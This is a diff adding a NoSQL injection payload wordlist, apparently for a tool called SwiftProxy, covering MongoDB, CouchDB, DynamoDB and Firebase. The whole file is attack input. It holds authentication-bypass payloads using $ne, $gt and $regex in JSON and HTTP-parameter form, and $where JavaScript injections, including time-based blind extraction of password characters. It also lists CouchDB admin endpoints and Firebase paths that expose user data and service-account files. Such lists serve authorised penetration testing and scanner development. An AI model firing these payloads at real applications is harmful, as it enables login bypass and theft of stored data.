@@ -1,0 +1,117 @@
+# SwiftProxy NoSQL Injection Payloads
+# Covers: MongoDB, CouchDB, DynamoDB, Firebase
+
+# ── Basic NoSQL Detection ──
+' || '1'=='1
+' || '1'=='1' //
+' || '1'=='1' //
+" || "1"=="1
+" || "1"=="1" //
+' || 1==1 //
+" || 1==1 //
+' && '1'=='2
+' || '1'=='1'%00
+' || 1==1//
+$gt
+$ne
+$gte
+$lte
+$regex
+$exists
+$nin
+$in
+$where
+
+# ── MongoDB Authentication Bypass ──
+' || '1'=='1
+' || '1'=='1' //
+' || 1==1//
+" || "1"=="1
+" || "1"=="1" //
+" || 1==1//
+' || 1==1 //
+{"username": {"$gt": ""}, "password": {"$gt": ""}}
+{"username": {"$ne": ""}, "password": {"$ne": ""}}
+{"username": {"$regex": ".*"}, "password": {"$regex": ".*"}}
+{"$where": "this.username == 'admin' && this.password == 'admin'"}
+{"$where": "1==1"}
+username[$ne]=null&password[$ne]=null
+username[$gt]=&password[$gt]=
+username[$regex]=.*&password[$regex]=.*
+user[$ne]=null&pass[$ne]=null
+user[$gt]=&pass[$gt]=
+user[$regex]=.*&pass[$regex]=.*
+
+# ── MongoDB Query Operators ──
+{"username": {"$gt": ""}}
+{"username": {"$ne": "fake"}}
+{"username": {"$in": ["admin", "root"]}}
+{"username": {"$nin": ["user", "test"]}}
+{"username": {"$exists": true}}
+{"username": {"$regex": "^admin"}}
+{"username": {"$regex": ".*"}}
+{"password": {"$ne": "fake"}}
+{"password": {"$regex": ".*"}}
+{"$where": "1==1"}
+{"$where": "this.username == 'admin'"}
+{"$where": "this.password.startsWith('flag')"}
+{"$where": "sleep(5000)"}
+{"$where": "this.password.match(/^a/) ? 1 : 0"}
+
+# ── MongoDB Injection via HTTP ──
+username[$regex]=.*&password[$regex]=.*
+username[$ne]=null&password[$ne]=null
+username[$gt]=&password[$gt]=
+username[$ne]=1&password[$ne]=1
+username[$nin][]=admin&password[$ne]=null
+username[$regex]=^a&password[$ne]=null
+username[$regex]=^admin.*&password[$regex]=.*
+login[$regex]=.*&password[$regex]=.*
+
+# ── NoSQL Time-Based Injection ──
+{"$where": "sleep(1000)"}
+{"$where": "this.username == 'admin' && sleep(1000)"}
+{"$where": "this.password.substr(0,1) == 'a' ? sleep(5000) : 1"}
+{"$where": "this.password.length == 32 ? sleep(3000) : 1"}
+{"$where": "typeof this.password == 'string' ? sleep(2000) : 1"}
+
+# ── CouchDB ──
+/_all_docs
+/_all_dbs
+/_users
+/_config
+/_utils
+/_session
+/_changes
+/_replicate
+/_active_tasks
+/_log
+/_stats
+/_dbs_info
+/_membership
+/_replicator
+/_node
+/_scheduler
+/_uuids
+/_normalize
+
+# ── DynamoDB ──
+ConditionExpression=attribute_exists(#attr)
+FilterExpression=attribute_exists(#attr)
+KeyConditionExpression=#key=:val
+ExpressionAttributeValues={":val":{"S":"test"}}
+ProjectionExpression=id,secret
+
+# ── Firebase ──
+/.json
+/.json?auth=
+/.json?print=pretty
+/users.json
+/users.json?auth=
+/admin.json
+/config.json
+/orders.json
+/settings.json
+/.settings/rules.json
+/.settings/service-account.json
+/.well-known/openid-configuration
